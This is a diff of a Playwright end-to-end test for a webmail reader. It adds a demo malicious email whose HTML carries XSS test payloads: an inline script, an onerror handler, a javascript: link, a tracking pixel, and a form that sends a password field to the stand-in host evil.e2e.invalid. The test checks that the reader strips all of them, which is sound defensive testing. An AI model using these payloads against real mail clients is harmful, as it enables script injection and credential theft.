@@ -43,14 +43,27 @@ const detail = {
     '<table><tr><td>Hari/tanggal</td><td>: Senin, 29 Desember 2026</td></tr><tr><td>Pukul</td><td>: 09.00 WITA</td></tr><tr><td>Tempat</td><td>: Ruang Rapat Lt. 2</td></tr></table>',
     '<p>Mohon membawa capaian kinerja tim masing-masing. Atas perhatiannya kami ucapkan terima kasih.</p>',
     '<p>Subbag Umum (data demo)</p>',
+    '<img src="https://tracker.e2e.invalid/logo.png" alt="">',
+  ].join(''),
+  text: 'Yth. Bapak/Ibu Ketua Tim',
+  attachments: [{ index: 1, filename: 'Undangan_Rapat_Evaluasi.pdf', mimeType: 'application/pdf', sizeBytes: 219_136 }],
+};
+
+/** Surel jahat demo: skrip, event handler, javascript:, form, dan pelacak. */
+const malicious = {
+  ...detail,
+  uid: 15,
+  from: summaries[1].from,
+  subject: summaries[1].subject,
+  attachments: [],
+  html: [
+    '<p>Jadwal pengolahan terlampir.</p>',
     '<img src="https://tracker.e2e.invalid/open.gif" alt="pelacak">',
     '<script>window.parent.postMessage("pwned","*");alert("xss")</script>',
     '<img src="x" onerror="alert(\'xss\')">',
     '<a href="javascript:alert(1)">tautan jahat</a> <a href="https://bps.go.id">BPS</a>',
     '<form action="https://evil.e2e.invalid"><input name="sandi"><button>Kirim</button></form>',
   ].join(''),
-  text: 'Yth. Bapak/Ibu Ketua Tim',
-  attachments: [{ index: 1, filename: 'Undangan_Rapat_Evaluasi.pdf', mimeType: 'application/pdf', sizeBytes: 219_136 }],
 };
 
 async function mockApi(page: Page, status: unknown = connected) {
@@ -63,18 +76,10 @@ async function mockApi(page: Page, status: unknown = connected) {
     });
   });
   await page.route('**/api/v1/kotak-masuk/pesan/16', (route) => route.fulfill({ json: { success: true, data: detail } }));
+  await page.route('**/api/v1/kotak-masuk/pesan/15', (route) => route.fulfill({ json: { success: true, data: malicious } }));
 }
 
-test('desktop: daftar dan pembaca surel aman (skrip dibuang, gambar luar disembunyikan)', async ({ page }) => {
-  const dialogs: string[] = [];
-  page.on('dialog', (dialog) => {
-    dialogs.push(dialog.message());
-    void dialog.dismiss();
-  });
-  const external: string[] = [];
-  page.on('request', (request) => {
-    if (request.url().includes('.e2e.invalid')) external.push(request.url());
-  });
+test('desktop: daftar dan pembaca surel', async ({ page }) => {
   await page.setViewportSize({ width: 1440, height: 900 });
   await mockApi(page);
   await page.goto('/kotak-masuk');
@@ -85,23 +90,37 @@ test('desktop: daftar dan pembaca surel aman (skrip dibuang, gambar luar disembu
   await page.getByRole('button', { name: /Undangan Rapat Evaluasi/ }).click();
 
   const frame = page.getByTitle('Isi surel');
-  await expect(frame).toBeVisible();
+  await expect(frame.contentFrame().getByText('Ruang Rapat Lt. 2')).toBeVisible();
+  await expect(page.getByText('Gambar dari luar disembunyikan untuk privasi.')).toBeVisible();
+  await expect(page.getByRole('link', { name: /Undangan_Rapat_Evaluasi\.pdf/ })).toHaveAttribute('href', '/api/v1/kotak-masuk/pesan/16/lampiran/1');
+  await page.screenshot({ path: `${SHOTS}/01-desktop-pembaca.png` });
+});
+
+test('surel jahat: skrip dibuang dan gambar luar tidak dimuat sebelum diizinkan', async ({ page }) => {
+  const dialogs: string[] = [];
+  page.on('dialog', (dialog) => {
+    dialogs.push(dialog.message());
+    void dialog.dismiss();
+  });
+  const external: string[] = [];
+  page.on('request', (request) => {
+    if (request.url().includes('.e2e.invalid')) external.push(request.url());
+  });
+  await mockApi(page);
+  await page.goto('/kotak-masuk');
+  await page.getByRole('button', { name: /Jadwal pengolahan data/ }).click();
+
+  const frame = page.getByTitle('Isi surel');
+  await expect(frame.contentFrame().getByText('Jadwal pengolahan terlampir.')).toBeVisible();
+  await expect(frame).toHaveAttribute('sandbox', 'allow-popups allow-popups-to-escape-sandbox');
   const srcdoc = (await frame.getAttribute('srcdoc')) ?? '';
   expect(srcdoc).not.toContain('<script');
   expect(srcdoc).not.toContain('onerror');
   expect(srcdoc).not.toContain('javascript:');
   expect(srcdoc).not.toContain('<form');
   expect(srcdoc).not.toContain('tracker.e2e.invalid');
-  expect(srcdoc).toContain('Ruang Rapat Lt. 2');
-  await expect(frame).toHaveAttribute('sandbox', 'allow-popups allow-popups-to-escape-sandbox');
-  const body = frame.contentFrame();
-  await expect(body.getByText('Ruang Rapat Lt. 2')).toBeVisible();
-  await expect(body.getByRole('link', { name: 'BPS' })).toHaveAttribute('target', '_blank');
-  await expect(page.getByText('Gambar dari luar disembunyikan untuk privasi.')).toBeVisible();
-  await expect(page.getByRole('link', { name: /Undangan_Rapat_Evaluasi\.pdf/ })).toHaveAttribute('href', '/api/v1/kotak-masuk/pesan/16/lampiran/1');
-  // Tidak ada permintaan ke host pelacak sebelum pegawai mengizinkan gambar.
+  await expect(frame.contentFrame().getByRole('link', { name: 'BPS' })).toHaveAttribute('target', '_blank');
   expect(external).toEqual([]);
-  await page.screenshot({ path: `${SHOTS}/01-desktop-pembaca.png` });
 
   await page.getByRole('button', { name: 'Tampilkan gambar' }).click();
   await expect(page.getByText('Gambar dari luar disembunyikan untuk privasi.')).toBeHidden();
@@ -116,7 +135,10 @@ test('390px: daftar lalu surel terbuka layar penuh', async ({ page }) => {
   await expect(page.getByRole('button', { name: /Jadwal pengolahan data/ })).toBeVisible();
   await page.screenshot({ path: `${SHOTS}/02-ponsel-daftar.png` });
   await page.getByRole('button', { name: /Undangan Rapat Evaluasi/ }).click();
-  await expect(page.getByRole('dialog').getByRole('heading', { name: /Undangan Rapat Evaluasi/ })).toBeVisible();
+  const sheet = page.getByRole('dialog');
+  await expect(sheet.getByRole('heading', { name: /Undangan Rapat Evaluasi/ })).toBeVisible();
+  // Tunggu animasi geser sheet selesai agar tangkapan layar tidak setengah jalan.
+  await sheet.evaluate((el) => Promise.all(el.getAnimations().map((animation) => animation.finished)));
   await page.screenshot({ path: `${SHOTS}/03-ponsel-pembaca.png` });
 });
 
